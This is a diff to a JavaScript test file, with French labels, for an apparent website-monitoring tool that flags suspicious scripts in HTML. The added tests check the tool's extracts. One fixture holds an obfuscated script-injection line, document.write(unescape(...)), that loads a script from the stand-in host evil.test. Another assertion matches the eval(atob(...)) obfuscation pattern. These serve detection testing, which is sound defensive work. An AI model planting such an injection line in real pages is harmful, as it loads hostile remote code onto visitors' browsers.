@@ -71,6 +71,7 @@ test('parseur HTML, sélecteurs et texte', () => {
   assert.deepEqual(f.linkHosts, ['evil.example.net']);
   assert.deepEqual(f.iframeHosts, ['spam.test']);
   assert.equal(f.suspects.length, 1);
+  assert.match(f.suspectContext[f.suspects[0]], /eval\(atob\("A+"\)\)/, 'extrait centré sur le passage suspect');
   assert.throws(() => selectAll(root, 'a:hover'));
 });
 
@@ -187,4 +188,15 @@ test.after(() => {
   site.close();
   fakeTelegram.close();
   dbm.db.close();
+});
+
+test('script suspect : l\'extrait montre le passage repéré, même loin du début du code', () => {
+  const code = `${'var x = 1; '.repeat(40)}document.write(unescape("%3Cscript src=//evil.test/x.js%3E%3C/script%3E"));${' var y = 2;'.repeat(40)}`;
+  const f = extractFeatures(parseHtml(`<html><body><script>${code}</script></body></html>`), 'https://www.example.fr/');
+  assert.equal(f.suspects.length, 1);
+  const ex = f.suspectContext[f.suspects[0]];
+  assert.ok(ex.startsWith('…') && ex.endsWith('…'));
+  assert.ok(ex.includes('document.write(unescape('), ex);
+  assert.ok(ex.length < 260, 'un extrait, pas le script entier');
+  assert.ok(!f.suspects[0].includes('document.write'), 'l\'identité (début du code) ne change pas : pas de nouvelle alerte après la mise à jour');
 });
